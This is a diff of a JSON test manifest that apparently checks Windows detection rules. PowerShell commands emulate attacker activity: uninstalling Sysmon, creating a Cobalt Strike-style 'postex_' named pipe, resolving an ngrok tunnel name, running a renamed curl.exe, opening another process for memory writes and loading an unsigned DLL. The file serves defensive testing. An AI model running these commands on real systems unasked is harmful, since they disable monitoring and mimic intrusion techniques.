-        "has": [
-          "auditpol.exe"
-        ]
-      }
+      "expect": ["include_disable_windows_auditing"],
+      "shows": [">1</EventID>", "auditpol.exe"]
     },
     {
       "family": "include_sysmon_configuration_changes",
       "goal": "sensor-stopped",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "& (Get-Item $env:SystemRoot\\Sysmon64*.exe | Select-Object -First 1).FullName -u {marker} /?"]
       ],
-      "as": "administrator, login",
-      "do": "& $sysmon -u $mark /?",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["include_sysmon_configuration_changes"],
+      "shows": [">1</EventID>", "Name='Image'>C:\\Windows\\Sysmon64", "{marker}"]
     },
     {
       "family": "include_cobaltstrike",
       "goal": "attack-tool-pipe",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$pipe = New-Object IO.Pipes.NamedPipeServerStream 'postex_{marker}'; $pipe.Dispose()"]
       ],
-      "as": "administrator, login",
-      "do": "$pipe = New-Object IO.Pipes.NamedPipeServerStream \"postex_$mark\"; $pipe.Dispose()",
-      "expect": {
-        "id": 17,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["include_cobaltstrike"],
+      "shows": [">17</EventID>", "{marker}"]
     },
     {
       "family": "include_suspicious_processes",
       "goal": "tunnel-or-paste-site-looked-up",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "Resolve-DnsName {marker}.ngrok.io; Start-Sleep -Seconds 3"]
       ],
-      "as": "administrator, login",
-      "do": "Resolve-DnsName \"$mark.ngrok.io\"",
-      "expect": {
-        "id": 22,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["include_suspicious_processes"],
+      "shows": [">22</EventID>", "{marker}"]
     },
     {
       "family": "include_suspicious_sources",
       "goal": "odd-program-connects-out",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "Copy-Item \"$env:SystemRoot\\System32\\curl.exe\" \"$env:PUBLIC\\{marker}.exe\"; & \"$env:PUBLIC\\{marker}.exe\" --silent --limit-rate 1K --max-time 5 --output NUL https://download.sysinternals.com/files/Sysmon.zip"]
       ],
-      "as": "administrator, login",
-      "do": "Copy-Item \"$env:SystemRoot\\System32\\curl.exe\" \"$env:PUBLIC\\$mark.exe\"; & \"$env:PUBLIC\\$mark.exe\" --silent --limit-rate 1K --max-time 5 --output NUL https://download.sysinternals.com/files/Sysmon.zip",
-      "undo": "Remove-Item \"$env:PUBLIC\\$mark.exe\" -Recurse -Force",
-      "expect": {
-        "id": 3,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:PUBLIC\\{marker}.exe\" -Recurse -Force"]
+      ],
+      "expect": ["include_suspicious_sources"],
+      "shows": [">3</EventID>", "{marker}"]
     },
     {
       "family": "include_hyperi_write_access",
       "goal": "process-memory-written",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "Add-Type -Namespace Hyperi -Name Api -MemberDefinition '[DllImport(\"kernel32\")] public static extern System.IntPtr OpenProcess(uint access, bool inherit, int id); [DllImport(\"kernel32\")] public static extern bool CloseHandle(System.IntPtr handle);'; $child = Start-Process ping.exe '-n 5 127.0.0.1' -PassThru -WindowStyle Hidden; $handle = [Hyperi.Api]::OpenProcess(0x28, $false, $child.Id); $null = [Hyperi.Api]::CloseHandle($handle); $child | Stop-Process"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force \"$work\\$mark\"; Add-Type -Namespace $mark -Name Api -MemberDefinition '[DllImport(\"kernel32\")] public static extern System.IntPtr OpenProcess(uint access, bool inherit, int id); [DllImport(\"kernel32\")] public static extern bool CloseHandle(System.IntPtr handle);'; $child = Start-Process ping.exe '-n 5 127.0.0.1' -PassThru -WindowStyle Hidden; $handle = ([type]\"$mark.Api\")::OpenProcess(0x28, $false, $child.Id); $null = ([type]\"$mark.Api\")::CloseHandle($handle); $child | Stop-Process",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 10,
-        "has": [
-          "ping.exe",
-          "0x1028"
-        ]
-      }
+      "expect": ["include_hyperi_write_access"],
+      "shows": [">10</EventID>", "ping.exe", "0x1028"]
     },
     {
       "family": "include_hyperi_odd_libraries",
       "goal": "unsigned-library-loaded",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "[IO.File]::WriteAllBytes(\"$env:PUBLIC\\{marker}.dll\", [IO.File]::ReadAllBytes(\"$env:SystemRoot\\System32\\version.dll\") + [byte]0)"],
+        ["powershell.exe", "-NoProfile", "-Command", "Add-Type -Namespace Hyperi -Name Api -MemberDefinition '[DllImport(\"kernel32\")] public static extern System.IntPtr LoadLibraryA(string path);'; [Hyperi.Api]::LoadLibraryA(\"$env:PUBLIC\\{marker}.dll\")"]
       ],
-      "as": "administrator, login",
-      "do": "[IO.File]::WriteAllBytes(\"$env:PUBLIC\\$mark.dll\", [IO.File]::ReadAllBytes(\"$env:SystemRoot\\System32\\version.dll\") + [byte]0); powershell.exe -NoProfile -Command \"Add-Type -Namespace a -Name b -MemberDefinition '[DllImport(\\`\"kernel32\\`\")] public static extern System.IntPtr LoadLibraryA(string path);'; [a.b]::LoadLibraryA('$env:PUBLIC\\$mark.dll')\"",
-      "undo": "Remove-Item \"$env:PUBLIC\\$mark.dll\" -Recurse -Force",
-      "expect": {
-        "id": 7,
-        "has": [
-          "{mark}.dll"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:PUBLIC\\{marker}.dll\" -Recurse -Force"]
+      ],
+      "expect": ["include_hyperi_odd_libraries"],
+      "shows": [">7</EventID>", "{marker}.dll"]
     }
   ],
   "untested": [
-    {
-      "family": "win-antimalware-detections",
-      "reason": "Microsoft's older antivirus isn't on a Windows that is still supported."
-    },
-    {
-      "family": "win-certificate-service",
-      "goal": "certificate-template-changed",
-      "reason": "Needs a certificate authority."
-    },
-    {
-      "family": "win-certificate-service-changed",
-      "goal": "certificate-template-changed",
-      "reason": "Needs a certificate authority."
-    },
-    {
-      "family": "win-ocsp-responder-changed",
-      "reason": "Needs an OCSP responder."
-    },
-    {
-      "family": "win-global-group-member-added",
-      "reason": "Needs a domain controller."
-    },
-    {
-      "family": "win-universal-group-member-added",
-      "reason": "Needs a domain controller."
-    },
-    {
-      "family": "win-group-member-removed",
-      "reason": "Needs a domain controller."
-    },
-    {
-      "goal": "domain-trust-changed",
-      "reason": "Needs two domains."
-    },
-    {
-      "family": "win-user-mode-drivers",
-      "goal": "usb-device-connected",
-      "reason": "Needs a device plugged in."
-    },
-    {
-      "family": "win-rdp-sessions",
-      "goal": "remote-desktop-session",
-      "reason": "Needs a remote desktop client that signs in."
-    },
-    {
-      "family": "win-rdp-authenticated",
-      "goal": "remote-desktop-session",
-      "reason": "Needs a remote desktop client that signs in."
-    },
-    {
-      "family": "win-rdp-refused",
-      "reason": "Needs a remote desktop client that signs in."
-    },
-    {
-      "family": "win-credential-manager-backup",
-      "reason": "Windows backs up Credential Manager only from its window, on the secure desktop."
-    },
-    {
-      "family": "win-firewall-service",
-      "reason": "Windows lets nobody stop the firewall service."
-    },
-    {
-      "family": "win-app-control-blocked",
-      "reason": "A policy that blocks files would hold on the test host after the test."
-    },
-    {
-      "family": "win-defender-blocked",
-      "reason": "Needs Defender's real-time protection, which the test hosts have off."
-    }
+    {"family": "win-antimalware-detections", "reason": "Microsoft's older antivirus isn't on a Windows that is still supported."},
+    {"family": "win-certificate-service", "reason": "Needs a certificate authority."},
+    {"family": "win-certificate-service-changed", "reason": "Needs a certificate authority."},
+    {"family": "win-ocsp-responder-changed", "reason": "Needs an OCSP responder."},
+    {"family": "win-global-group-member-added", "reason": "Needs a domain controller."},
+    {"family": "win-universal-group-member-added", "reason": "Needs a domain controller."},
+    {"family": "win-group-member-removed", "reason": "Needs a domain controller."},
+    {"family": "win-user-mode-drivers", "reason": "Needs a device plugged in."},
+    {"family": "win-rdp-sessions", "reason": "Needs a remote desktop client that signs in."},
+    {"family": "win-rdp-authenticated", "reason": "Needs a remote desktop client that signs in."},
+    {"family": "win-rdp-refused", "reason": "Needs a remote desktop client that signs in."},
+    {"family": "win-credential-manager-backup", "reason": "Windows backs up Credential Manager only from its window, on the secure desktop."},
+    {"family": "win-firewall-service", "reason": "Windows lets nobody stop the firewall service."},
+    {"family": "win-app-control-blocked", "reason": "A policy that blocks files would hold on the test host after the test."},
+    {"family": "win-defender-blocked", "reason": "Needs Defender's real-time protection, which the test hosts have off."}
   ]
 }
